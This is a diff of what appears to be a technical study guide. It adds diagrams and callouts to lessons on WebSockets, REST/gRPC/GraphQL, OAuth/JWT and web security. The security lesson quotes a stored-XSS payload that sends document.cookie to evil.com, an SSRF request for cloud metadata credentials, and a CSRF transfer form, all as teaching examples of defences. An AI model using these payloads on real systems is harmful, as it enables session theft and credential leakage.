+ {"lane":"Short poll","start":10,"end":10.6,"label":"got 7s","kind":"comm","hl":true},
+ {"lane":"Short poll","start":15,"end":15.6,"label":"","kind":"comm"},
+ {"lane":"Short poll","start":20,"end":20.6,"label":"got 19s","kind":"comm","hl":true},
+ {"lane":"Short poll","start":25,"end":25.6,"label":"","kind":"comm"},
+ {"lane":"Long poll","start":0,"end":7,"label":"held request","kind":"idle"},
+ {"lane":"Long poll","start":7.3,"end":19,"label":"held request","kind":"idle"},
+ {"lane":"Long poll","start":19.3,"end":30,"label":"held request","kind":"idle"},
+ {"lane":"SSE / WS","start":0,"end":30,"label":"one open connection, events pushed at 7 and 19","kind":"work"}],
+ "markers":[{"at":7,"label":"event"},{"at":19,"label":"event"}],
+ "caption":"Short polling adds up to one interval of delay and mostly empty requests; the others deliver immediately."}
+```
 
 ## Short polling
 
@@ -1775,13 +2595,36 @@ Connection: Upgrade
 Sec-WebSocket-Accept: s3pPLMBiTxaQ9kYGzzhZRbK+xOo=
 ```
 
+```diagram
+{"type":"sequence","title":"WebSocket: from HTTP to full duplex","actors":["Browser","Server"],"gap":260,"reveal":true,"messages":[
+ {"from":"Browser","to":"Server","label":"GET /chat  Upgrade: websocket","why":"An ordinary HTTP/1.1 request with Upgrade headers, a random Sec-WebSocket-Key, cookies, and Origin."},
+ {"from":"Server","to":"Browser","label":"101 Switching Protocols","hl":true,"why":"The server checks Origin and auth, then answers with Sec-WebSocket-Accept derived from the key. HTTP is over on this connection."},
+ {"from":"Browser","to":"Server","label":"frame: text (masked)","why":"Client frames are XOR-masked so caching proxies can't be tricked into seeing an HTTP request inside."},
+ {"from":"Server","to":"Browser","label":"frame: text","why":"The server pushes whenever it wants: no request needed."},
+ {"from":"Server","to":"Browser","label":"ping","style":"dashed","why":"Heartbeats keep NAT and load balancer idle timers from killing the quiet connection, and detect dead peers."},
+ {"from":"Browser","to":"Server","label":"pong","style":"dashed","why":"Automatic reply."}]}
+```
+
 The server computes Accept as Base64(SHA-1(key + a fixed GUID)). This is not security; it proves the server really speaks WebSocket and is not a confused HTTP server or cache.
 
 After the 101 response, the same TCP connection carries WebSocket frames: text, binary, ping, pong, close. Client-to-server frames are masked (XORed with a random key) to prevent cache-poisoning attacks on intermediaries. `wss://` runs over TLS, like `https://`.
 
-Security: browsers do not apply CORS to WebSockets. The server must check the `Origin` header itself and authenticate (cookie or token) during the handshake, or any site could open a socket using the victim's cookies (cross-site WebSocket hijacking).
+> [!PITFALL] CORS does not protect WebSockets
+> Browsers do not apply CORS to WebSockets. The server must check the `Origin` header itself and authenticate (cookie or token) during the handshake, or any site could open a socket using the victim's cookies (cross-site WebSocket hijacking).
 
 ## Scaling WebSockets
+
+```diagram
+{"type":"flow","title":"Fan-out across WebSocket servers","gap":[180,90],"nodes":[
+ {"id":"a","label":"User A","kind":"actor","col":0,"row":0},
+ {"id":"b","label":"User B","kind":"actor","col":0,"row":2},
+ {"id":"lb","label":"Load balancer","sub":"sticky, long-lived","col":1,"row":1},
+ {"id":"s1","label":"WS server 1","col":2,"row":0},
+ {"id":"s2","label":"WS server 2","col":2,"row":2},
+ {"id":"ps","label":"Pub/sub","sub":"Redis, Kafka, NATS","kind":"queue","col":2,"row":1,"hl":true}],
+ "edges":[{"from":"a","to":"lb"},{"from":"b","to":"lb"},{"from":"lb","to":"s1","label":"A's socket"},{"from":"lb","to":"s2","label":"B's socket"},{"from":"s1","to":"ps","label":"publish"},{"from":"ps","to":"s2","label":"deliver"}],
+ "caption":"A messages B: server 1 cannot reach B's socket, so it publishes; server 2 is subscribed and pushes."}
+```
 
 - Stateful connections: each server holds connections in memory, so you cannot simply round-robin each message. Load balancers must support long-lived upgraded connections.
 - Fan-out across servers: user A is connected to server 1, user B to server 2. Use a pub/sub backplane (Redis pub/sub, Kafka, NATS) so server 1 can publish a message that server 2 delivers.
@@ -1809,13 +2652,32 @@ For audio, video, and data directly between browsers (peer to peer), mostly over
 
 ## Pitfalls
 
-- Choosing WebSockets for one-way notifications: SSE is simpler and plays better with HTTP infrastructure.
-- Forgetting idle timeouts on load balancers (often 60 s), which kill quiet sockets without heartbeats.
-- Assuming CORS protects WebSocket endpoints.
+> [!PITFALL] WebSockets for one-way data
+> Choosing WebSockets for one-way notifications: SSE is simpler and plays better with HTTP infrastructure.
+
+> [!PITFALL] Idle timeouts
+> Forgetting idle timeouts on load balancers (often 60 s), which kill quiet sockets without heartbeats.
+
+> [!PITFALL] CORS and sockets
+> Assuming CORS protects WebSocket endpoints.
+
+> [!DEEP] Beyond the basics: HTTP/2, WebTransport, and a million sockets
+> - **SSE over HTTP/2** removes the 6-connections-per-origin cap, because every stream shares one connection. That, plus plain-HTTP friendliness, is why LLM APIs (OpenAI, Anthropic) stream tokens as SSE.
+> - **WebSockets over HTTP/2 and HTTP/3** (RFC 8441, RFC 9220) use an extended CONNECT method so a socket becomes one stream on a shared connection instead of a dedicated TCP connection.
+> - **WebTransport** (over HTTP/3) offers multiple reliable streams plus unreliable datagrams to browsers, avoiding TCP head-of-line blocking for games and live media; supported in Chromium and Firefox.
+> - **Connection density**: with epoll/kqueue an event loop can hold hundreds of thousands to millions of idle sockets per machine (WhatsApp famously ran about 2 million connections per Erlang server in 2012). The limits are memory per connection (kernel buffers + app state), file-descriptor limits, and ephemeral ports at proxies, not CPU.
+> - **Backpressure**: a slow client makes its send buffer grow without bound. Servers must cap per-connection queues and drop, coalesce (send only the latest state) or disconnect slow consumers.
+> - **WebRTC numbers**: roughly 10-20% of calls need TURN relays (symmetric NATs, strict firewalls), and TURN bandwidth is often the largest cost in a video product.
 
 ### Interview angle
 
-Appears in system design ("design WhatsApp", "live comments", "notification system"). Justify the choice, then discuss connection servers, a pub/sub layer for fan-out, presence, heartbeats, and reconnection. For "design Zoom", mention WebRTC, STUN/TURN, and SFUs.
+> [!INTERVIEW]
+> Appears in system design ("design WhatsApp", "live comments", "notification system"). Justify the choice, then discuss connection servers, a pub/sub layer for fan-out, presence, heartbeats, and reconnection. For "design Zoom", mention WebRTC, STUN/TURN, and SFUs.
+
+> [!REMEMBER]
+> - Polling wastes requests; long polling holds them; SSE streams one way; WebSockets go both ways.
+> - WebSocket = HTTP Upgrade → 101 → frames; check Origin yourself (no CORS).
+> - Scale sockets with a pub/sub backplane, heartbeats, and jittered reconnects.
 
 ### Check yourself
 - How does long polling differ from short polling? :: The server holds the request open until data is available (or a timeout) instead of replying immediately with nothing.
@@ -1836,9 +2698,19 @@ Appears in system design ("design WhatsApp", "live comments", "notification syst
 # API styles: REST, gRPC, GraphQL
 <!-- mins: 11 | tags: networks, api-design, rest, grpc, graphql -->
 
+> [!TLDR]
+> REST models an API as resources (URLs) acted on by HTTP methods: universal and cache-friendly. gRPC is contract-first RPC with compact protobuf over HTTP/2 and built-in streaming: ideal between internal services. GraphQL lets clients ask for exactly the fields they need from one typed endpoint, at the cost of harder caching and query-cost control. Choose by who the client is.
+
 ## The problem
 
 Once two programs can exchange HTTP messages, they still need conventions: how to name operations, shape data, handle errors, and evolve without breaking clients. REST, gRPC, and GraphQL are three popular answers, each optimised for a different situation.
+
+```diagram
+{"type":"compare","title":"Three API styles","cols":[
+ {"title":"REST","points":["Resources + HTTP verbs","JSON, human-readable","HTTP caching and CDNs just work","Over- and under-fetching"],"verdict":"Public APIs, CRUD"},
+ {"title":"gRPC","points":["Typed RPC from .proto","Binary protobuf over HTTP/2","4 streaming modes, deadlines","No native browser support"],"verdict":"Internal services","hl":true},
+ {"title":"GraphQL","points":["One endpoint, typed schema","Client picks fields","N+1 and cost control needed","Hard to cache"],"verdict":"Varied client UIs"}]}
+```
 
 ## REST
 
@@ -1867,6 +2739,14 @@ DELETE /orders/981                             delete            -> 204
 - Pagination: offset (`?offset=40&limit=20`) is simple but slow on deep pages and skips or duplicates items when data changes. Cursor pagination (`?after=opaque_cursor`) is stable and efficient; preferred for feeds.
 - Versioning: in the URL (`/v1/`), or in a header. Prefer additive, backward-compatible changes.
 - Idempotency keys for unsafe operations that clients may retry.
+
+```diagram
+{"type":"array","title":"Why offset pagination skips items","rows":[{"label":"feed","cells":["p1","p2","p3","p4","p5","p6"]}],
+ "steps":[
+  {"rows":[{"label":"feed","cells":["p1","p2","p3","p4","p5","p6"],"ok":[0,1,2]}],"window":{"row":0,"from":0,"to":2,"label":"page 1: offset 0"},"note":"The client reads page 1 (limit 3): p1, p2, p3."},
+  {"rows":[{"label":"feed","cells":["p1","p2","p3","p4","p5","p6"],"bad":[0]}],"note":"Meanwhile p1 is deleted (or the feed is re-sorted)."},
+  {"rows":[{"label":"feed","cells":["p2","p3","p4","p5","p6"],"dim":[0,1],"bad":[2]}],"window":{"row":0,"from":3,"to":4,"label":"page 2: offset 3"},"note":"Offset 3 now starts at p5: p4 is silently skipped. A cursor 'after p3' would have resumed at p4."}]}
+```
 
 Strengths: universal (any language, curl, browsers), human-readable, HTTP caching and CDNs work naturally. Weaknesses: over-fetching (you get the whole user when you need the name), under-fetching (N extra calls to assemble a screen), and loose contracts unless you add OpenAPI.
 
@@ -1900,7 +2780,15 @@ How it works:
 - Runs over HTTP/2: multiplexing many calls on one connection, and four call types: unary, server streaming, client streaming, bidirectional streaming.
 - Deadlines propagate across services, and cancellation works end to end.
 
-Schema evolution: never reuse or change a field number. Adding new fields is safe; old clients ignore unknown fields, and missing fields get defaults. Deleted field numbers should be marked `reserved`.
+```diagram
+{"type":"array","title":"GetOrderRequest{id: 150} on the wire","rows":[
+ {"label":"protobuf","cells":["08","96","01"],"hl":[0],"marks":["tag","150","…"],"indices":false},
+ {"label":"JSON","cells":["{","\"","i","d","\"",":","1","5","0","}"],"indices":false}],
+ "caption":"3 bytes vs 10: 0x08 means 'field 1, varint'; 0x96 0x01 is 150 in 7-bit groups. The name 'id' never travels."}
+```
+
+> [!PITFALL] Field numbers are forever
+> Schema evolution: never reuse or change a field number. Adding new fields is safe; old clients ignore unknown fields, and missing fields get defaults. Deleted field numbers should be marked `reserved`.
 
 Strengths: performance, strict contracts, code generation, streaming. Ideal for internal microservice communication. Weaknesses: browsers cannot speak native gRPC (they need gRPC-Web through a proxy), binary payloads are hard to inspect by eye, and HTTP caching does not apply. L7 load balancing is required, because one long-lived HTTP/2 connection would pin all calls to one backend under an L4 balancer.
 
@@ -1928,6 +2816,19 @@ The server implements resolvers, one function per field. This is great for clien
 Costs and pitfalls:
 
 - The N+1 problem: resolving `orders` for each of 50 users naively makes 50 database queries. Fix with batching (DataLoader) that collects the IDs and makes one query.
+
+```diagram
+{"type":"sequence","title":"N+1 queries vs DataLoader batching","actors":["GraphQL server","Database"],"gap":260,"messages":[
+ {"divider":"naive resolvers"},
+ {"from":"GraphQL server","to":"Database","label":"SELECT users LIMIT 50"},
+ {"from":"GraphQL server","to":"Database","label":"orders WHERE user_id = 1"},
+ {"from":"GraphQL server","to":"Database","label":"… 49 more, one per user","style":"dashed"},
+ {"divider":"with DataLoader"},
+ {"from":"GraphQL server","to":"Database","label":"SELECT users LIMIT 50"},
+ {"from":"GraphQL server","to":"Database","label":"orders WHERE user_id IN (1..50)","hl":true}],
+ "caption":"DataLoader collects keys requested in the same tick and issues one batched query: 51 round trips become 2."}
+```
+
 - Caching is harder: everything is usually a POST to `/graphql`, so CDN and HTTP caching do not work out of the box (persisted queries help).
 - Abuse: a client can send a deeply nested, very expensive query. You need depth limits, complexity scoring, and timeouts.
 - Errors often come back as HTTP 200 with an `errors` array, which complicates monitoring.
@@ -1945,17 +2846,36 @@ Costs and pitfalls:
 | Streaming | Via SSE/WebSockets | Built-in, bidirectional | Subscriptions |
 | Best for | Public APIs, simple CRUD | Internal service-to-service | Client-driven UIs, aggregating backends |
 
-A common real architecture: GraphQL or REST at the edge for clients (often a backend-for-frontend), gRPC between internal services.
+> [!KEY]
+> A common real architecture: GraphQL or REST at the edge for clients (often a backend-for-frontend), gRPC between internal services.
 
 ## Pitfalls
 
-- Calling any JSON-over-HTTP API "RESTful" while using `POST /getUser`.
-- Changing protobuf field numbers, which silently corrupts data between old and new versions.
-- Adopting GraphQL without guarding query cost or solving N+1.
+> [!PITFALL] RPC in REST clothing
+> Calling any JSON-over-HTTP API "RESTful" while using `POST /getUser`.
+
+> [!PITFALL] Renumbering protobuf fields
+> Changing protobuf field numbers, which silently corrupts data between old and new versions.
+
+> [!PITFALL] Unguarded GraphQL
+> Adopting GraphQL without guarding query cost or solving N+1.
+
+> [!DEEP] Under the hood of each style
+> - **Richardson maturity model**: level 0 = one endpoint, RPC over POST; level 1 = resources; level 2 = HTTP verbs and status codes (where most "REST" APIs stop); level 3 = hypermedia (HATEOAS). Roy Fielding's 2000 dissertation defines REST; he has said APIs without hypermedia are not REST.
+> - **Protobuf wire format**: each field is a tag = (field_number << 3) | wire_type, followed by a varint, fixed 32/64-bit value, or length-delimited bytes. Negative `int32/int64` values always take 10 bytes; use `sint32/sint64` (zigzag encoding) for fields that are often negative. Field numbers 1-15 fit in a one-byte tag, so give them to frequent fields.
+> - **Why browsers cannot speak gRPC**: gRPC sends its status (`grpc-status`, `grpc-message`) in HTTP/2 trailers, and browser fetch APIs do not expose trailers or full frame control. gRPC-Web (and Buf's Connect protocol) move the status into the body so a plain fetch works, usually via an Envoy translation.
+> - **gRPC load balancing**: because calls multiplex on long-lived connections, many teams use client-side balancing (the client resolves all backends and spreads calls, with health checks) or a service-mesh sidecar, and set `MAX_CONNECTION_AGE` on servers so connections are periodically recycled and rebalanced.
+> - **GraphQL at scale**: persisted queries (the client sends a hash of a pre-registered query) shrink requests, allow GET + CDN caching, and block arbitrary queries. Federation (Apollo) composes one supergraph from many service subgraphs.
 
 ### Interview angle
 
-"REST vs gRPC vs GraphQL, which would you choose?" Answer by context: public API for third parties (REST), internal high-throughput calls (gRPC), mobile and web clients with different data needs (GraphQL). Follow-ups: pagination strategies, API versioning, and idempotency.
+> [!INTERVIEW]
+> "REST vs gRPC vs GraphQL, which would you choose?" Answer by context: public API for third parties (REST), internal high-throughput calls (gRPC), mobile and web clients with different data needs (GraphQL). Follow-ups: pagination strategies, API versioning, and idempotency.
+
+> [!REMEMBER]
+> - REST = resources + verbs + status codes; cursor pagination for feeds; additive versioning.
+> - gRPC = protobuf over HTTP/2, never reuse field numbers, needs L7 or client-side balancing.
+> - GraphQL = client-shaped queries; solve N+1 with DataLoader and limit query cost.
 
 ### Check yourself
 - What are the core REST constraints? :: Client-server, stateless, cacheable, uniform interface, layered system (plus optional code-on-demand).
@@ -1976,6 +2896,9 @@ A common real architecture: GraphQL or REST at the edge for clients (often a bac
 # Authentication: sessions, cookies, JWT, OAuth 2.0, OIDC, SSO
 <!-- mins: 14 | tags: security, auth, cookies, jwt, oauth, oidc, sso -->
 
+> [!TLDR]
+> Because HTTP is stateless, every request must prove who sent it: either an opaque session ID in a hardened cookie (simple, instantly revocable) or a signed self-contained JWT (stateless, hard to revoke). OAuth 2.0 lets an app act on your behalf with a scoped token instead of your password (authorization code + PKCE); OIDC adds an ID token so the app also learns who you are, and SSO reuses one IdP session across apps.
+
 ## The problem
 
 HTTP is stateless, so every request must somehow prove who is making it. Two separate questions:
@@ -1984,6 +2907,9 @@ HTTP is stateless, so every request must somehow prove who is making it. Two sep
 - Authorisation (authZ): what are you allowed to do?
 
 This lesson covers how a login is remembered across requests, and how one service can let another act on a user's behalf.
+
+> [!ANALOGY]
+> A session cookie is a cloakroom ticket: a meaningless number, and the cloakroom (server) holds your coat (state). A JWT is a signed passport: everything is written on it and anyone who trusts the issuer can read it, but you cannot cancel it until it expires.
 
 ## Server-side sessions with cookies
 
@@ -2019,6 +2945,15 @@ Payload:  {"iss":"https://auth.example.com","sub":"42","aud":"orders-api",
 Signature: RS256 signature over base64url(header) + "." + base64url(payload)
 ```
 
+```diagram
+{"type":"stack","title":"Anatomy of a JWT","layers":[
+ {"label":"Header","sub":"alg, typ, kid","tag":"part 1"},
+ {"label":"Payload (claims)","sub":"iss, sub, aud, exp, scope","tag":"part 2"},
+ {"label":"Signature","sub":"sign(part1 + '.' + part2)","tag":"part 3","hl":true}],
+ "side":[{"label":"Base64url only: readable by anyone","from":0,"to":1}],
+ "caption":"The signature gives integrity, not secrecy: never put secrets in the payload."}
+```
+
 The server verifies the signature and reads the claims without any database lookup. This makes JWTs attractive for stateless services and microservices.
 
 - HS256: HMAC with a shared secret. Every verifier can also mint tokens.
@@ -2026,14 +2961,27 @@ The server verifies the signature and reads the claims without any database look
 
 ### JWT pitfalls
 
-- Signed, not encrypted: anyone can Base64-decode the payload. Never put secrets or sensitive personal data in it.
-- No easy revocation: a stolen token is valid until `exp`. Mitigate with short-lived access tokens (5 to 15 minutes) plus refresh tokens that can be revoked, or a denylist (which reintroduces state).
-- `alg: none` and algorithm confusion: libraries that trust the header's `alg` can be tricked into skipping verification, or into verifying an HS256 token using the RS256 public key as the HMAC secret. Always pin the expected algorithm.
+> [!PITFALL] Signed is not encrypted
+> Anyone can Base64-decode the payload. Never put secrets or sensitive personal data in it.
+
+> [!PITFALL] No easy revocation
+> A stolen token is valid until `exp`. Mitigate with short-lived access tokens (5 to 15 minutes) plus refresh tokens that can be revoked, or a denylist (which reintroduces state).
+
+> [!PITFALL] Algorithm confusion
+> `alg: none` and algorithm confusion: libraries that trust the header's `alg` can be tricked into skipping verification, or into verifying an HS256 token using the RS256 public key as the HMAC secret. Always pin the expected algorithm.
+
 - Not validating `exp`, `iss`, and `aud`: a token issued for another service may be accepted.
 - Storing in `localStorage`: readable by any XSS. An `HttpOnly` cookie is safer (then CSRF defences are needed).
 - Size: JWTs sent on every request can be large.
 
-Sessions vs JWT in one line: sessions are simple, revocable, and stateful; JWTs are stateless and easy to verify across services, but hard to revoke.
+```diagram
+{"type":"compare","title":"Sessions vs JWT","cols":[
+ {"title":"Server-side session","points":["Opaque random ID in a cookie","Lookup in Redis/DB per request","Delete the record = instant logout","Shared store needed across servers"],"verdict":"Simple, revocable, stateful"},
+ {"title":"JWT access token","points":["Claims + signature in the token","Verified locally with a public key","Valid until exp, even if stolen","Easy across many services"],"verdict":"Stateless, hard to revoke","hl":true}]}
+```
+
+> [!KEY]
+> Sessions vs JWT in one line: sessions are simple, revocable, and stateful; JWTs are stateless and easy to verify across services, but hard to revoke.
 
 ## OAuth 2.0: delegated authorisation
 
@@ -2066,9 +3014,23 @@ Roles:
 7. Client calls the Photos API with Authorization: Bearer <access_token>.
 ```
 
-Why the code exchange step: the access token never travels through the browser's URL (history, logs, referrers). Only a short-lived, one-time code does.
+```diagram
+{"type":"sequence","title":"Authorization code flow with PKCE","actors":["User + browser","App","Auth server","API"],"gap":120,"reveal":true,"messages":[
+ {"from":"App","to":"App","label":"verifier, challenge","why":"The app makes a random code_verifier and challenge = BASE64URL(SHA256(verifier)). The verifier stays secret inside the app."},
+ {"from":"App","to":"User + browser","label":"redirect /authorize","why":"Carries client_id, redirect_uri, scope, state, and the code_challenge (not the verifier)."},
+ {"from":"User + browser","to":"Auth server","label":"log in + consent","why":"The password is typed only at the auth server, never into the app."},
+ {"from":"Auth server","to":"User + browser","label":"redirect ?code&state","why":"A short-lived, one-time code travels through the browser. The app checks state matches what it sent (anti-CSRF)."},
+ {"from":"User + browser","to":"App","label":"code arrives at /cb","why":"Delivered to the registered redirect URI."},
+ {"from":"App","to":"Auth server","label":"POST /token code + verifier","hl":true,"why":"Back channel. The server checks SHA256(verifier) == challenge, so a thief holding only the code cannot redeem it."},
+ {"from":"Auth server","to":"App","label":"access (+ refresh, id) token","why":"Tokens never appear in a URL. With OIDC, an id_token says who the user is."},
+ {"from":"App","to":"API","label":"Bearer access_token","why":"The API validates signature, exp, aud and scope, then serves only what the scope allows."}]}
+```
 
-Why PKCE: mobile apps and single-page apps cannot keep a client secret. If an attacker intercepts the code (e.g. a malicious app registered for the same redirect scheme), they still cannot redeem it without the `code_verifier`, which never left the legitimate client. PKCE is now recommended for all clients.
+> [!WHY] Why the code exchange step
+> The access token never travels through the browser's URL (history, logs, referrers). Only a short-lived, one-time code does.
+
+> [!WHY] Why PKCE
+> Mobile apps and single-page apps cannot keep a client secret. If an attacker intercepts the code (e.g. a malicious app registered for the same redirect scheme), they still cannot redeem it without the `code_verifier`, which never left the legitimate client. PKCE is now recommended for all clients.
 
 Other flows:
 
@@ -2080,7 +3042,8 @@ Refresh tokens are long-lived and used only at the token endpoint to get new acc
 
 ## OpenID Connect (OIDC): authentication on top of OAuth
 
-OAuth answers "may this app access the photos?", not "who is the user?". Using an access token as proof of identity is a known mistake.
+> [!PITFALL] Access token is not identity
+> OAuth answers "may this app access the photos?", not "who is the user?". Using an access token as proof of identity is a known mistake.
 
 OIDC adds identity: request scope `openid` (plus `profile`, `email`), and the token response includes an ID token, a JWT with claims like `sub` (stable user ID), `iss`, `aud` (your client ID), `exp`, and `nonce`. The client validates it and now knows who logged in. A `/userinfo` endpoint returns more profile data. "Sign in with Google" is OIDC.
 
@@ -2094,13 +3057,32 @@ Protocols: OIDC (modern, JSON/JWT) and SAML 2.0 (older, XML assertions, common i
 
 ## Pitfalls
 
-- Confusing authentication with authorisation; using OAuth access tokens as login proof without OIDC.
-- Skipping `state` (callback CSRF) or not validating `redirect_uri` exactly (open redirect leading to code theft).
-- Long-lived JWTs without a revocation story.
+> [!PITFALL] AuthN vs authZ
+> Confusing authentication with authorisation; using OAuth access tokens as login proof without OIDC.
+
+> [!PITFALL] Sloppy callbacks
+> Skipping `state` (callback CSRF) or not validating `redirect_uri` exactly (open redirect leading to code theft).
+
+> [!PITFALL] Immortal JWTs
+> Long-lived JWTs without a revocation story.
+
+> [!DEEP] Modern token hygiene: rotation, sender-constraining, BFF, passkeys
+> - **Refresh token rotation with reuse detection**: every refresh returns a new refresh token and invalidates the old one. If an old one is ever presented again, someone stole it, so the server revokes the whole token family and forces re-login.
+> - **Bearer vs sender-constrained tokens**: a bearer token works for whoever holds it. DPoP (RFC 9449) binds a token to a key pair held by the client: every request carries a fresh signed proof (method, URL, timestamp), so a token copied from logs is useless. mTLS-bound tokens (RFC 8705) do the same with client certificates.
+> - **OAuth 2.1** (draft consolidating best practice, RFC 9700 security BCP): PKCE required for all clients, implicit and password grants removed, exact redirect URI matching, refresh tokens sender-constrained or rotated.
+> - **Backend-for-frontend (BFF)**: for SPAs, keep OAuth tokens on a small server and give the browser only an `HttpOnly; Secure; SameSite` session cookie, so XSS cannot exfiltrate tokens. This is now the recommended pattern for high-value browser apps.
+> - **Passkeys (WebAuthn/FIDO2)**: the device holds a private key per site; login is a signature over a server challenge, bound to the origin, so phishing sites cannot reuse it and there is no shared secret to leak. They replace passwords, not OAuth/OIDC, which still carry the result between services.
+> - **JWT key rotation**: the `kid` header selects a key from the issuer's JWKS; publish the new key before signing with it and keep the old one until all tokens signed with it expire.
 
 ### Interview angle
 
-"Sessions vs JWT?", "walk me through OAuth", "what does PKCE protect against?", "how does SSO work?". For design rounds: an API gateway validates JWTs (signature, exp, aud) at the edge, services trust gateway-propagated identity or re-verify, and short access tokens are paired with revocable refresh tokens.
+> [!INTERVIEW]
+> "Sessions vs JWT?", "walk me through OAuth", "what does PKCE protect against?", "how does SSO work?". For design rounds: an API gateway validates JWTs (signature, exp, aud) at the edge, services trust gateway-propagated identity or re-verify, and short access tokens are paired with revocable refresh tokens.
+
+> [!REMEMBER]
+> - Session cookie = opaque ID + server state (HttpOnly, Secure, SameSite); JWT = signed claims, hard to revoke.
+> - OAuth authorization code + PKCE: code via browser, tokens via back channel, verifier proves the redeemer.
+> - OAuth = access (authZ); OIDC ID token = identity (authN); SSO = shared IdP session.
 
 ### Check yourself
 - What do HttpOnly, Secure, and SameSite=Lax each do? :: HttpOnly blocks JavaScript access; Secure sends only over HTTPS; Lax withholds the cookie on cross-site subrequests and POSTs but allows top-level GET navigations.
@@ -2122,6 +3104,9 @@ Protocols: OIDC (modern, JSON/JWT) and SAML 2.0 (older, XML assertions, common i
 # Web security: SOP, CORS, CSRF, XSS, injection, SSRF, OWASP
 <!-- mins: 15 | tags: security, cors, csrf, xss, sql-injection, ssrf, owasp -->
 
+> [!TLDR]
+> Browsers isolate sites with the same-origin policy, which blocks reading other origins but not sending to them; CORS is the server's opt-in to let another origin read. CSRF abuses auto-attached cookies (fix: SameSite, tokens), XSS runs attacker script inside your origin (fix: contextual encoding, CSP), injection mixes data into code (fix: parameterised queries), and SSRF makes your server fetch internal URLs (fix: allowlists, block private IPs).
+
 ## The problem
 
 A browser runs code from many websites at once and holds your cookies for all of them. Without rules, a malicious page could read your bank account page. Servers, meanwhile, take input from anyone on the internet. Most web vulnerabilities come down to one of two mistakes: trusting input, or trusting the browser to send only what you intended.
@@ -2130,7 +3115,8 @@ A browser runs code from many websites at once and holds your cookies for all of
 
 An origin is the triple (scheme, host, port). `https://app.com:443` and `https://api.app.com` are different origins; so are `http://app.com` and `https://app.com`.
 
-SOP: a script from one origin can send many requests to another origin (form posts, image loads, fetch), but it cannot read the responses or access the other origin's DOM and storage. Note the subtlety: SOP restricts reading, not sending. That gap is why CSRF exists.
+> [!KEY] SOP restricts reading, not sending
+> A script from one origin can send many requests to another origin (form posts, image loads, fetch), but it cannot read the responses or access the other origin's DOM and storage. That gap is why CSRF exists.
 
 ## CORS: controlled relaxation of SOP
 
@@ -2160,11 +3146,31 @@ Access-Control-Max-Age: 600
 
 Only if the preflight passes does the browser send the real request. For requests with cookies, the server must send `Access-Control-Allow-Credentials: true`, and `Access-Control-Allow-Origin` cannot be `*`.
 
-Key insight: CORS is enforced by browsers to protect users. It is not a server-side access control; curl and attacker servers ignore it. Reflecting any `Origin` back with credentials allowed is a serious misconfiguration.
+```diagram
+{"type":"sequence","title":"CORS preflight for DELETE with Authorization","actors":["app.com script","Browser","api.app.com"],"gap":170,"reveal":true,"messages":[
+ {"from":"app.com script","to":"Browser","label":"fetch(DELETE, auth header)","why":"Cross-origin, non-simple method and a custom header: the browser will not send it blindly."},
+ {"from":"Browser","to":"api.app.com","label":"OPTIONS + Origin, Req-Method","why":"Preflight: 'would you accept DELETE with an authorization header from https://app.com?' No body, no cookies."},
+ {"from":"api.app.com","to":"Browser","label":"204 Allow-Origin, Methods","hl":true,"why":"The server opts in for this origin, method and header, and says the answer may be cached for 600 s."},
+ {"from":"Browser","to":"api.app.com","label":"DELETE /orders/9","why":"Only now is the real request sent."},
+ {"from":"api.app.com","to":"Browser","label":"200 + Allow-Origin","why":"The real response must also carry Access-Control-Allow-Origin."},
+ {"from":"Browser","to":"app.com script","label":"response readable","why":"The browser lets the script read it. Without the headers, the script would get a CORS error."}]}
+```
+
+> [!KEY] CORS protects users, not servers
+> CORS is enforced by browsers to protect users. It is not a server-side access control; curl and attacker servers ignore it. Reflecting any `Origin` back with credentials allowed is a serious misconfiguration.
 
 ## CSRF (cross-site request forgery)
 
 The attacker's page makes your browser send a state-changing request to a site where you are logged in; the browser attaches your cookies automatically.
+
+```diagram
+{"type":"sequence","title":"A CSRF attack (cookie without SameSite)","actors":["Victim browser","evil.com","bank.com"],"gap":170,"reveal":true,"messages":[
+ {"from":"Victim browser","to":"bank.com","label":"log in → Set-Cookie: sid","why":"Earlier, the victim logged into the bank. The session cookie sits in the browser."},
+ {"from":"Victim browser","to":"evil.com","label":"visit evil page","why":"The victim opens a link or ad."},
+ {"from":"evil.com","to":"Victim browser","label":"auto-submitting form","why":"The page contains a hidden form targeting bank.com/transfer."},
+ {"from":"Victim browser","to":"bank.com","label":"POST /transfer  Cookie: sid","hl":true,"why":"The browser attaches bank.com's cookie automatically. The bank sees a valid session."},
+ {"note":"Transfer done. evil.com cannot read the reply, and does not need to.","over":["evil.com","bank.com"],"why":"SameSite=Lax/Strict, CSRF tokens or Origin checks would have stopped the cookie or the request."}]}
+```
 
 ```text
 <form action="https://bank.com/transfer" method="POST">
@@ -2189,6 +3195,15 @@ The attacker gets their JavaScript to run in your site's origin. It can then rea
 - Stored XSS: malicious script saved in the database (a comment like `<script>fetch('https://evil.com?c='+document.cookie)</script>`) and served to every viewer.
 - Reflected XSS: script in a URL parameter echoed into the page, e.g. `/search?q=<script>...</script>`, delivered via a crafted link.
 - DOM-based XSS: purely client-side; JavaScript takes data from `location.hash` or similar and writes it into `innerHTML`.
+
+```diagram
+{"type":"sequence","title":"Stored XSS","actors":["Attacker","shop.com","Victim browser"],"gap":170,"reveal":true,"messages":[
+ {"from":"Attacker","to":"shop.com","label":"comment: <script>…</script>","why":"The server stores the comment without sanitising it."},
+ {"from":"Victim browser","to":"shop.com","label":"GET /product/7","why":"Any user views the product page."},
+ {"from":"shop.com","to":"Victim browser","label":"HTML with the raw comment","why":"The comment is inserted without HTML encoding, so the browser parses it as code."},
+ {"from":"Victim browser","to":"Victim browser","label":"script runs as shop.com","hl":true,"why":"Same origin as the site: it can read the DOM, call APIs with the victim's cookies, read non-HttpOnly tokens."},
+ {"from":"Victim browser","to":"Attacker","label":"stolen data","style":"dashed","why":"Exfiltration. Output encoding would have rendered the comment as text; CSP would have blocked the inline script."}]}
+```
 
 Defences:
 
@@ -2225,6 +3240,17 @@ POST /preview  {"url": "http://169.254.169.254/latest/meta-data/iam/security-cre
 ```
 
 The server, which sits inside the network, fetches cloud metadata and leaks credentials. This was the core of the 2019 Capital One breach.
+
+```diagram
+{"type":"flow","title":"SSRF: the server becomes the attacker's proxy","gap":[180,90],"nodes":[
+ {"id":"a","label":"Attacker","kind":"actor","col":0,"row":0},
+ {"id":"app","label":"Preview service","sub":"fetches any URL","col":1,"row":0,"hl":true},
+ {"id":"md","label":"169.254.169.254","sub":"cloud metadata","kind":"store","col":2,"row":0},
+ {"id":"db","label":"Internal admin API","sub":"no auth inside VPC","kind":"external","col":2,"row":1}],
